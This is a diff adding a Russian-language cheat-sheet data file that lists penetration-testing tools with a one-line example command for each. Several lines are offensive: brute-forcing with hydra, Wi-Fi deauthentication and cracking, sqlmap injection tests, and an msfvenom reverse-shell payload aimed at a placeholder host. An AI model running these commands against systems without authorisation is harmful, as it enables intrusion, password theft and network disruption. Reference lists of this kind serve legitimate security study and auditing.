@@ -1,0 +1,33 @@
+ping|Проверка доступности узла (ICMP)|ping -c 4 8.8.8.8
+whois|Данные о владельце домена/IP|whois example.com
+dig|Запросы DNS-записей|dig any example.com
+host|Простой DNS-запрос|host example.com
+dnsrecon|Сбор DNS-записей и поддоменов|dnsrecon -d example.com
+traceroute|Маршрут пакетов до цели|traceroute -m 20 example.com
+nmap|Сканер портов, служб и ОС|nmap -sV 192.168.1.1
+whatweb|Определение веб-стека сайта|whatweb https://example.com
+theHarvester|Сбор e-mail и поддоменов|theHarvester -d example.com -b all
+curl|Работа с HTTP-запросами|curl -I https://example.com
+httpx|Информация об HTTP-сервисах|httpx -u https://example.com
+nikto|Скан уязвимостей веб-сервера|nikto -h https://example.com
+gobuster|Перебор директорий и vhost|gobuster dir -u http://site/ -w wordlist.txt
+dirb|Перебор веб-директорий|dirb http://example.com
+sqlmap|Автотест SQL-инъекций|sqlmap -u "http://x/?id=1" --batch
+wpscan|Аудит WordPress|wpscan --url http://example.com
+nuclei|Шаблонный скан уязвимостей|nuclei -u http://example.com
+hashcat|Взлом хешей (GPU, быстрый)|hashcat -m 0 hash.txt wordlist.txt
+john|Взлом хешей (CPU, автоопределение)|john hash.txt
+hydra|Сетевой перебор паролей|hydra -l admin -P pass.txt IP ssh
+crunch|Генерация словарей|crunch 4 8 abc -o out.txt
+cewl|Словарь паролей из текста сайта|cewl -m 4 https://example.com
+zip2john|Извлечение хеша из ZIP-архива|zip2john archive.zip
+iwconfig|Список беспроводных интерфейсов|iwconfig
+airmon-ng|Включение/выключение режима монитора|airmon-ng start wlan0
+airodump-ng|Захват и анализ Wi-Fi сетей|airodump-ng wlan0mon
+aireplay-ng|Атаки на Wi-Fi (деаутентификация)|aireplay-ng -0 3 -a BSSID wlan0mon
+aircrack-ng|Взлом WPA/WEP из захвата|aircrack-ng -w wordlist.txt capture.cap
+wifite|Автоматический аудит Wi-Fi|wifite
+searchsploit|Поиск готовых эксплойтов|searchsploit apache 2.4.49
+msfconsole|Metasploit Framework (интерактив)|msfconsole
+msfvenom|Генерация payload'ов|msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=x LPORT=y -f exe
+setoolkit|Social Engineering Toolkit (интерактив)|setoolkit
